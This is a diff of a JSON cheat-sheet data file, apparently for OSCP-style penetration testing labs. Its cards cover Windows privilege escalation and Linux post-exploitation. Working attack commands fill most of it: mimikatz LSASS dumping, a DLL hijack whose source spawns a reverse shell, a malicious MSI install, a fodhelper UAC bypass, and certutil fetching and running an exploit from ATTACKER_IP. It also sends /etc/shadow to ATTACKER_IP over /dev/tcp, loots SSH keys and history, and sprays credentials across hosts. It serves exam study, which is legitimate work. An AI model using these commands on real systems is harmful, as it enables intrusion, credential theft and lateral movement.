-    "note": "Often evades simpler AV than procdump; still blocked by LSASS protection."
-   },
-   {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
-    "explanation": "mimikatz on the target: dump in-memory creds directly",
-    "note": "privilege::debug works from an elevated admin cmd (not only SYSTEM); very commonly caught by AV."
-   }
-  ],
-  "conditional": {
-   "when": "whoami /priv shows SeDebugPrivilege (typically when you are already local admin or an equivalent context)"
-  },
-  "seeAlso": [
-   {
-    "id": "v3-adx-6",
-    "title": "LSASS credential dump methods",
-    "why": "the full set of LSASS dump methods"
-   }
-  ]
  },
  {
   "id": "v3-wpe-10",
@@ -17465,6 +17071,194 @@
   "seeAlso": null
  },
  {
+  "id": "v3-sa-42a",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "DLL hijacking",
+  "description": "Windows searches for DLLs in predictable locations. If a service or app loads a missing DLL from a writable directory, replace it with your payload.",
+  "commands": [
+   {
+    "cmd": "icacls \"C:\\Program Files\\VulnApp\\\"",
+    "explanation": "Check whether the application directory is writable by your user"
+   },
+   {
+    "cmd": "x86_64-w64-mingw32-gcc -shared -o evil.dll dll.c",
+    "explanation": "Cross-compile the malicious DLL on Kali (mingw)"
+   },
+   {
+    "cmd": "copy evil.dll \"C:\\Program Files\\VulnApp\\missing.dll\"",
+    "explanation": "Place the DLL where the target looks for it (the missing/hijackable name)"
+   },
+   {
+    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
+    "explanation": "Restart the service to force it to load your DLL"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "PrivescCheck",
+    "url": "https://github.com/itm4n/PrivescCheck"
+   }
+  ],
+  "guides": [
+   {
+    "label": "DLL Hijacking (ired.team)",
+    "url": "https://www.ired.team/offensive-security/privilege-escalation/t1038-dll-hijacking"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find an app or service that loads a missing DLL from a directory you can write, then drop your DLL there.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A reverse-shell payload staged and a listener up; the DLL is cross-compiled on Kali"
+   }
+  ],
+  "expected": "icacls shows (W)/(F) for your user on the target directory if it is writable. After placing the DLL and restarting the service, your listener catches a shell as the service account. A tool like Process Monitor / PrivescCheck is what identifies the missing DLL and search path in the first place.",
+  "interpretation": "This vector has two independent requirements and the icacls check only confirms one. You need a writable directory that sits on the DLL search order for a process running at higher privilege, AND you need to know which DLL name that process tries and fails (or can be made) to load - a writable Program Files folder with no hijackable load is not exploitable. Identifying the missing DLL normally comes from Process Monitor or an enumerator, not from icacls alone, so do not treat a writable directory as a finding by itself. The restart must run the service as SYSTEM or another admin for the escalation to mean anything. The DLL is built on Kali and transferred in; a 64-bit process needs a 64-bit DLL, and a mismatched architecture simply fails to load.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in Evidence, then: Privileged group abuse."
+   },
+   {
+    "set": "done_none",
+    "when": "No writable directory lies on the search path of any higher-priv process, or no hijackable load exists - no DLL vector here. COMPLETE.",
+    "next": "v3-sa-42b"
+   },
+   {
+    "set": "review",
+    "when": "You have a writable directory but have not confirmed a missing/hijackable DLL load - trace it with Process Monitor first. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "The DLL is caught by AV, or the service will not restart - adjust the payload or find another trigger. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "x86_64-w64-mingw32-gcc hijack.cpp --shared -o <MISSING>.dll",
+    "explanation": "Build the hijack DLL. The payload goes in DllMain under DLL_PROCESS_ATTACH, and it runs as whoever launches the application"
+   },
+   {
+    "cmd": "echo '#include <windows.h>\\nBOOL APIENTRY DllMain(HMODULE h,DWORD r,LPVOID l){if(r==DLL_PROCESS_ATTACH){system(\"C:\\\\Windows\\\\Temp\\\\rev.exe\");}return TRUE;}' > dll.c",
+    "explanation": "Minimal DLL source that spawns your reverse shell on load (DLL_PROCESS_ATTACH)",
+    "note": "Writing from cmd mangles the escapes; keep the source on Kali and compile there."
+   }
+  ],
+  "conditional": {
+   "when": "enumeration shows a service or application loading a DLL from a writable directory, or failing to find a DLL it searches for"
+  },
+  "seeAlso": null
+ },
+ {
+  "id": "v3-sa-40",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Scheduled tasks & startup programs",
+  "description": "Scheduled tasks running as SYSTEM that reference writable scripts can be hijacked.",
+  "commands": [
+   {
+    "cmd": "schtasks /query /fo LIST /v | findstr /i \"task run author next\"",
+    "explanation": "List tasks showing the command they run, the author and the schedule - scan the \"Run As User\" and \"Task To Run\" fields"
+   },
+   {
+    "cmd": "icacls \"C:\\path\\to\\scheduled\\script.bat\"",
+    "explanation": "Check whether the file a promising task runs is writable by you"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Windows PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
+   },
+   {
+    "label": "Windows PrivEsc: Scheduled Task/Job",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-scheduled-task-job-t1573-005/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find a scheduled task running as SYSTEM (or another admin) whose script or binary you can overwrite.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "schtasks prints a block per task. The fields that matter are Run As User (SYSTEM or an admin is the prize), Task To Run (the script/binary path) and the schedule. icacls on that path shows whether you have (W)/(F).",
+  "interpretation": "A SYSTEM task is only a win if the file it runs is writable by you and the task will fire again (on a schedule you can wait for, or a trigger you can cause). A task running as your own user or a low-privileged account gains you nothing. Watch for noise: the built-in Windows tasks (under \\Microsoft\\Windows\\) are numerous and almost never the answer - a task with a non-default name and a path under C:\\, ProgramData or a user directory is the lead. Confirm the writable path with icacls before planting anything; a task you cannot wait out or trigger is a finding to note, not an immediate win. The Run-key queries here overlap with the dedicated registry-autorun card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A SYSTEM/admin task whose script or binary you can overwrite, and which will run again - plant the payload and wait for the trigger. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Tasks listed cleanly and none that run as a higher privilege point at a path you can write - no task vector here."
+   },
+   {
+    "set": "review",
+    "when": "A promising task exists but you cannot confirm the path is writable or that it will fire again - verify before acting. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "schtasks access is denied - fall back to the automated enumerators. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "schtasks /query /fo LIST /v",
+    "explanation": "Full verbose dump of every scheduled task when the filtered view hides something"
+   },
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "explanation": "HKLM Run key - machine-wide autorun programs, covered in depth by the registry-autorun card"
+   },
+   {
+    "cmd": "reg query HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "explanation": "HKCU Run key - current-user autorun programs"
+   }
+  ],
+  "seeAlso": null
+ },
+ {
   "id": "v3-wpe-11",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Registry autorun exploitation",
@@ -17555,6 +17349,212 @@
   "conditional": {
    "when": "an autorun entry points at a binary you can write, and a higher-privileged user will log in (or you can cause a reboot/login) to trigger it"
   },
+  "seeAlso": null
+ },
+ {
+  "id": "v3-sa-42",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "AlwaysInstallElevated & UAC bypass",
+  "description": "AlwaysInstallElevated lets any user install MSI as SYSTEM. UAC bypass techniques work if you're a local admin but in a medium-integrity context.",
+  "commands": [
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+    "explanation": "Read the HKLM AlwaysInstallElevated value - must be 0x1"
+   },
+   {
+    "cmd": "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+    "explanation": "Read the HKCU AlwaysInstallElevated value - BOTH keys must be 0x1 for the attack to work"
+   },
+   {
+    "cmd": "msiexec /quiet /qn /i evil.msi",
+    "explanation": "Install your MSI; with both keys set it runs as SYSTEM"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Complete Windows PrivEsc",
+    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
+   },
+   {
+    "label": "Windows PrivEsc: AlwaysInstallElevated",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-alwaysinstallelevated/"
+   },
+   {
+    "label": "Windows PrivEsc: Bypass UAC",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-bypass-uac/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether AlwaysInstallElevated is set so you can install an MSI as SYSTEM, and gauge your integrity level for UAC.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A malicious MSI built on Kali (e.g. with msfvenom) and transferred in, if the policy is set"
+   }
+  ],
+  "expected": "Each reg query either prints AlwaysInstallElevated REG_DWORD 0x1, prints 0x0, or reports the value does not exist. The attack is live only when BOTH the HKLM and HKCU queries return 0x1. The integrity check prints your level.",
+  "interpretation": "The single mistake to avoid: one key set to 0x1 is not exploitable. Both HKLM\\...\\Installer and HKCU\\...\\Installer must read 0x1 - if either is 0x0 or missing, this vector is dead, so check both before building any MSI. \"Value does not exist\" is the normal, non-vulnerable case and is a complete result, not an error. The UAC portion is a different situation: it only matters if you are already a local administrator running at medium integrity, where the goal is to move from medium to high integrity, not to gain a new account. Start-Process -Verb RunAs triggers a consent prompt and is not an unattended bypass; on an exam box with no interactive session it will not silently elevate, so do not count on it as your escalation.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Either key is 0x0 or missing - AlwaysInstallElevated is not exploitable here, move on."
+   },
+   {
+    "set": "review",
+    "when": "You are a local admin at medium integrity and need a UAC bypass - this needs a real bypass technique, not just RunAs. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "reg query is denied - use PowerUp/WinPEAS, which report this policy."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f && reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /ve /t REG_SZ /d \"powershell -e <B64>\" /f && start C:\\Windows\\System32\\fodhelper.exe",
+    "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards"
+   },
+   {
+    "cmd": "whoami /groups | findstr /i \"medium\"",
+    "explanation": "Check your integrity level - \"medium\" means UAC is restricting your admin token"
+   },
+   {
+    "cmd": "Start-Process powershell -Verb RunAs",
+    "explanation": "Attempt to relaunch elevated via the RunAs verb",
+    "note": "Raises a consent prompt; it is not a silent/unattended UAC bypass and will not elevate without an interactive session."
+   }
+  ],
+  "seeAlso": null
+ },
+ {
+  "id": "v3-sa-42c",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows kernel exploits",
+  "description": "Check systeminfo for OS version and missing patches. Match against known CVEs. Common OSCP targets run older unpatched Windows.",
+  "commands": [
+   {
+    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\"",
+    "explanation": "Pull the OS name, version and architecture - the three fields that drive exploit matching"
+   },
+   {
+    "cmd": "wmic qfe list brief",
+    "explanation": "List installed hotfixes; gaps are what a missing-patch exploit depends on"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "wesng (Exploit Suggester)",
+    "url": "https://github.com/bitsadmin/wesng"
+   },
+   {
+    "label": "Watson",
+    "url": "https://github.com/rasta-mouse/Watson"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/windows-privilege-escalation-for-oscp-and-beyond-cheat-sheet-b2c4a025dc6c"
+   },
+   {
+    "label": "Windows PrivEsc: Kernel Exploit",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-kernel-exploit/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Capture the OS build and patch level and decide whether a known kernel exploit is a realistic route.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "WES-NG and its database available on Kali for the offline match"
+   }
+  ],
+  "expected": "systeminfo prints the OS name/version/build, architecture and a Hotfix(s) list. The short findstr version gives just the fields you need to feed a suggester. wmic qfe lists the installed KBs. Few or no hotfixes on an old build is the signal worth chasing.",
+  "interpretation": "A kernel exploit is a late resort, not a first move: misconfiguration, tokens and credentials solve far more exam boxes and a kernel exploit can crash the target, costing you a revert. Read the suggester output as a ranked list of candidates, not confirmed vulnerabilities - it works from the systeminfo patch list, which can be incomplete, so verify the build against the exploit before running anything. A modern, fully patched build returning no plausible candidate is a complete result: kernel is not the way in, go back to the configuration vectors. This card overlaps the dedicated WES-NG card; use whichever you have open. If you do run an exploit, stage a precompiled, tested binary rather than compiling on the target.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credible missing-patch exploit matched to this exact build - stage a tested binary and try it last. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Build is current/patched and no plausible kernel candidate exists - rule kernel out, return to config/token/credential vectors."
+   },
+   {
+    "set": "review",
+    "when": "The suggester lists candidates but the patch list looks incomplete or ambiguous - verify the build before trusting it. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "systeminfo output is unavailable or stripped - gather the build another way before matching. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
+    "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box"
+   },
+   {
+    "cmd": "systeminfo",
+    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
+   },
+   {
+    "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
+    "explanation": "wesng on Kali against the saved systeminfo - privesc CVEs with public exploits only",
+    "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/exploit.exe C:\\Windows\\Temp\\exploit.exe && C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "Transfer and run the chosen kernel exploit",
+    "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
+   }
+  ],
+  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam.",
   "seeAlso": null
  },
  {
@@ -18060,24 +18060,22 @@
  {
   "id": "v3-sa-postlinux",
   "phase": "Standalone: Linux Post-Exploitation",
-  "title": "Linux post-exploit — flag, dump, loot, spray, move on",
-  "description": "After root on a Linux box: flag first, then every credential store only root can read, then what the host reaches, then every secret goes across the set before you start the next box. Work the low-priv card first if you came in as a user.",
+  "title": "Root on this host — proof, dump, loot, spray",
+  "description": "Pick how you are root here - SSH creds from Kali, a user shell with sudo, or a root shell already - then flag first, every credential store, what the host reaches, and spray it all before the next box.",
   "commands": [
    {
-    "cmd": "cat /root/proof.txt; id; hostname; ip a",
-    "explanation": "Step one, before anything else: the flag with id, hostname and the IP in a single frame. A revert takes it with it"
+    "cmd": "ssh '<USER>'@$IP",
+    "explanation": "Log in with the password. If it is root's you are done with this section; if not, sudo -i next",
+    "section": "SHELL",
+    "route": "SSH creds / key (from Kali)"
    },
    {
-    "cmd": "cat /etc/shadow; ls -la /root /home/*",
-    "explanation": "Step two: shadow hashes (only entries with a $-prefixed hash are worth copying to Kali), then every home directory you could not read before"
-   },
-   {
-    "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
-    "explanation": "SSH private keys, the best find on this card: each one is a login on whichever box its owner reaches"
-   },
-   {
-    "cmd": "cat /home/*/.bash_history /root/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo\\|scp'",
-    "explanation": "History files, which leak passwords typed on the command line more often than any config file does"
+    "cmd": "chmod 600 id_rsa && ssh -i id_rsa '<USER>'@$IP",
+    "explanation": "Same login with a private key - ssh refuses a key file other users can read",
+    "section": "SHELL",
+    "route": "SSH creds / key (from Kali)",
+    "fallback": true,
+    "useWhen": "you have a key, not a password"
    }
   ],
   "links": [
@@ -18123,7 +18121,7 @@
    }
   ],
   "expected": "/etc/shadow lines look like user:$6$salt$hash:19000:0:99999:7:::. Accounts whose hash field is * or ! have no usable password and nothing to crack. john prints each password as it cracks it and ends with a session-completed line. The find and grep commands print paths one per line, or nothing at all.",
-  "interpretation": "Most shadow entries are service accounts whose password field is * or !, which is not a hash - feeding those to john wastes a run, so filter to the $-prefixed lines first. The prefix also decides the format, and getting it wrong is the usual reason john reports no hashes loaded. Cracking a Linux password matters mainly for reuse: the same string on a web application, a database or a Windows account is the actual prize, so spray what you crack rather than admiring it. SSH keys are better than passwords here - try each against every host and every username you have seen, and note that an encrypted key needs converting before it can be cracked at all. One concrete gap: the history command covers /home/* only, so root's own history file is not included, and that is frequently the richest file on the box - read it separately. Check whether the host is domain-joined before you decide this is a standalone: a Kerberos configuration or a cached ticket means anything you find here may be a domain credential and the AD workflow applies. Finally, capture the privileged proof with id or whoami and the host's addresses in the same screenshot before you start pillaging, and record which host each credential came from - unattributed loot is nearly useless later.\n\nSame order as the Windows side, and for the same reason: the first step is the one a revert destroys. Read the flag and screenshot it - contents, id, hostname and ip addr in one frame, on that host - before you start pillaging. Then harvest: shadow, SSH keys, shell history, and the config files under /var/www and every home directory, because a database password in an application config is the commonest reusable credential on a Linux box. Then ask whether this host reaches somewhere the last one did not - ip a, ip route, ss -anp - since a second NIC or a loopback-only service is the pivot. Then undo what you changed: the SUID copy you planted, the cron line you appended, the user you added.",
+  "interpretation": "Most shadow entries are service accounts whose password field is * or !, which is not a hash - feeding those to john wastes a run, so filter to the $-prefixed lines first. The prefix also decides the format, and getting it wrong is the usual reason john reports no hashes loaded. Cracking a Linux password matters mainly for reuse: the same string on a web application, a database or a Windows account is the actual prize, so spray what you crack rather than admiring it. SSH keys are better than passwords here - try each against every host and every username you have seen, and note that an encrypted key needs converting before it can be cracked at all. Check whether the host is domain-joined before you decide this is a standalone: a Kerberos configuration or a cached ticket means anything you find here may be a domain credential and the AD workflow applies. Finally, capture the privileged proof with id or whoami and the host's addresses in the same screenshot before you start pillaging, and record which host each credential came from - unattributed loot is nearly useless later.\n\nSame order as the Windows side, and for the same reason: the first step is the one a revert destroys. Read the flag and screenshot it - contents, id, hostname and ip addr in one frame, on that host - before you start pillaging. Then harvest: shadow, SSH keys, shell history, and the config files under /var/www and every home directory, because a database password in an application config is the commonest reusable credential on a Linux box. Then ask whether this host reaches somewhere the last one did not - ip a, ip route, ss -anp - since a second NIC or a loopback-only service is the pivot. Then undo what you changed: the SUID copy you planted, the cron line you appended, the user you added.",
   "decision": [
    {
     "set": "done_find",
@@ -18144,32 +18142,127 @@
   ],
   "alternatives": [
    {
-    "cmd": "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
-    "explanation": "Crack the shadow hashes on Kali while the rest of this runs. A cracked root or user password is reused on the next box more often than not"
+    "cmd": "sudo -i",
+    "explanation": "Root from the user you logged in as, when sudo -l showed (ALL). Limited sudo rights are an escalation - work them on the Linux PE tab first",
+    "section": "SHELL",
+    "route": "SSH creds / key (from Kali)"
+   },
+   {
+    "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+    "explanation": "A real terminal first: sudo asks for the password on a TTY, and a raw reverse shell hangs or refuses without one",
+    "section": "SHELL",
+    "route": "User shell + sudo"
+   },
+   {
+    "cmd": "script -qc /bin/bash /dev/null",
+    "explanation": "Same TTY without python",
+    "section": "SHELL",
+    "route": "User shell + sudo",
+    "fallback": true,
+    "useWhen": "there is no python3 on the box"
+   },
+   {
+    "cmd": "sudo -i",
+    "explanation": "Root shell, when sudo -l showed (ALL). Limited sudo rights are an escalation - work them on the Linux PE tab first",
+    "section": "SHELL",
+    "route": "User shell + sudo"
+   },
+   {
+    "cmd": "sudo su -",
+    "explanation": "Same root shell through su",
+    "section": "SHELL",
+    "route": "User shell + sudo",
+    "fallback": true,
+    "useWhen": "sudo -i is refused but sudo su is allowed"
+   },
+   {
+    "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+    "explanation": "Upgrade to a TTY before the long output below - then Ctrl+Z, stty raw -echo; fg on Kali for a shell that survives Ctrl+C",
+    "section": "SHELL",
+    "route": "Root shell on the box"
+   },
+   {
+    "cmd": "script -qc /bin/bash /dev/null",
+    "explanation": "Same TTY without python",
+    "section": "SHELL",
+    "route": "Root shell on the box",
+    "fallback": true,
+    "useWhen": "there is no python3 on the box"
+   },
+   {
+    "cmd": "cat /root/proof.txt; id; hostname; ip a",
+    "explanation": "Step one, before anything else: the flag with id, hostname and the IP in a single frame. A revert takes it with it",
+    "section": "PROOF"
+   },
+   {
+    "cmd": "find / -name proof.txt 2>/dev/null",
+    "explanation": "Find it when it is not in /root",
+    "section": "PROOF",
+    "fallback": true,
+    "useWhen": "proof.txt is not in /root"
+   },
+   {
+    "cmd": "cat /etc/shadow; ls -la /root /home/*",
+    "explanation": "Shadow hashes (only entries with a $-prefixed hash are worth copying to Kali as shadow), then every home directory you could not read before",
+    "section": "DUMP"
+   },
+   {
+    "cmd": "nc -lvnp 4444 > shadow",
+    "explanation": "Kali: catch the file instead of copying it from the terminal",
+    "section": "DUMP",
+    "fallback": true,
+    "useWhen": "the shadow file is too long to copy cleanly"
+   },
+   {
+    "cmd": "cat /etc/shadow > /dev/tcp/ATTACKER_IP/4444",
+    "explanation": "On the box (bash): send it to that listener. Ctrl+C the listener once it returns",
+    "section": "DUMP",
+    "fallback": true
+   },
+   {
+    "cmd": "john shadow --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Kali: crack the copied shadow while the rest of this runs - john reads the shadow format directly. A cracked password is reused on the next box more often than not",
+    "section": "DUMP"
+   },
+   {
+    "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
+    "explanation": "SSH private keys, the best find on this card: each one is a login on whichever box its owner reaches",
+    "section": "LOOT"
+   },
+   {
+    "cmd": "cat /home/*/.bash_history /root/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo\\|scp'",
+    "explanation": "History files, which leak passwords typed on the command line more often than any config file does",
+    "section": "LOOT"
    },
    {
     "cmd": "cat /home/*/.ssh/authorized_keys /root/.ssh/authorized_keys 2>/dev/null; cat /home/*/.ssh/config 2>/dev/null",
-    "explanation": "Who is allowed in by key, and which hosts these users SSH to. The usernames and host entries are your next targets"
+    "explanation": "Who is allowed in by key, and which hosts these users SSH to. The usernames and host entries are your next targets",
+    "section": "LOOT"
    },
    {
     "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ /home/ /root/ 2>/dev/null | grep -v 'Binary' | head -40; cat /root/.my.cnf /root/.pgpass /root/.git-credentials /home/*/.git-credentials 2>/dev/null; grep -h 'credentials=\\|password=' /etc/fstab /root/.smbcredentials 2>/dev/null",
-    "explanation": "Loot on disk that root can read: application passwords, root's database and git client files, and SMB mount credentials in fstab. Passwords written down beat passwords cracked"
+    "explanation": "Loot on disk that root can read: application passwords, root's database and git client files, and SMB mount credentials in fstab. Passwords written down beat passwords cracked",
+    "section": "LOOT"
    },
    {
     "cmd": "cat /etc/krb5.conf 2>/dev/null; realm list 2>/dev/null; ls -la /etc/krb5.keytab /tmp/krb5cc_* /var/lib/sss/db/ 2>/dev/null",
-    "explanation": "Domain-joined or not. A realm, a keytab, ccache files in /tmp or an SSSD cache mean this box holds domain credentials: copy /tmp/krb5cc_* to Kali and use them with export KRB5CCNAME=, and switch to the AD set with everything above"
+    "explanation": "Domain-joined or not. A realm, a keytab, ccache files in /tmp or an SSSD cache mean this box holds domain credentials: copy /tmp/krb5cc_* to Kali and use them with export KRB5CCNAME=, and switch to the AD set with everything above",
+    "section": "LOOT"
    },
    {
     "cmd": "ss -tlnp; ip route",
-    "explanation": "Does this host reach somewhere the last one did not. A database bound to localhost or a second route is the pivot - a tunnel before the next box"
+    "explanation": "Does this host reach somewhere the last one did not. A database bound to localhost or a second route is the pivot - a tunnel before the next box",
+    "section": "NETWORK"
    },
    {
     "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
-    "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on"
+    "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on",
+    "section": "SPRAY"
    },
    {
     "cmd": "ssh -i id_rsa '<USER>'@'<NEXT_IP>'",
-    "explanation": "And every key you found against every other host, as every user who had it - set the next box's IP. Then clean up what you changed on this box"
+    "explanation": "And every key you found against every other host, as every user who had it - set the next box's IP. Then clean up what you changed on this box",
+    "section": "SPRAY"
    }
   ],
   "workflow": true,
@@ -18178,7 +18271,9 @@
     "id": "v8-ref-openbox",
     "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
    }
-  ]
+  ],
+  "pickerLabel": "I am root here with",
+  "pickerAll": "show all"
  },
  {
   "id": "v3-sa-retriage",
